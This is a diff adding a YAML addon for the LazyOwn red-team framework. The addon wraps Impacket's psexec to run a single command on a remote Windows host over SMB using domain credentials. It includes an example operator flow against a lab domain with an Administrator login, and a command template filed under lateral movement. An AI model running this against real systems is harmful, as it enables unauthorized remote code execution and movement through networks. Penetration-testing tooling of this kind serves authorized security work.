@@ -1,0 +1,52 @@
+name: psexec_py_headless
+description: |
+  Headless Impacket PSExec command runner, the non-interactive surface of the
+  `psexec_py` command. Where `psexec_py` selects credential files and asks
+  for the remote command interactively, this addon renders the Impacket
+  target from the payload credentials and executes one command supplied via
+  the runtime argument.
+
+  Operator flow:
+    assign rhost 10.0.0.20
+    assign domain redlab.local
+    assign username Administrator
+    assign password 'DomainAdminPassword.'
+    psexec_py_headless --arg1 'cmd.exe /c whoami'
+  or use the default command:
+    psexec_py_headless
+
+  Requirements: impacket-psexec in PATH (`sudo apt install impacket`).
+
+  Remote execution uses the Impacket PSExec service path; expect a service
+  creation event on the target. Use only against authorized lab targets.
+author: LazyOwn RedTeam
+version: '1.0'
+enabled: true
+update: false
+os: any
+quote_classic: true
+trigger: []
+params:
+- name: rhost
+  type: string
+  required: true
+  description: Target host running SMB.
+- name: domain
+  type: string
+  required: true
+  description: Active Directory domain.
+- name: username
+  type: string
+  required: true
+  description: SMB username.
+- name: password
+  type: string
+  required: true
+  description: SMB password.
+args:
+  arg1: cmd.exe /c whoami
+tool:
+  name: impacket-psexec
+  execute_command: impacket-psexec {domain}/{username}:{password}@{rhost} {arg1}
+category: 08. Lateral Movement
+module_type: auxiliary
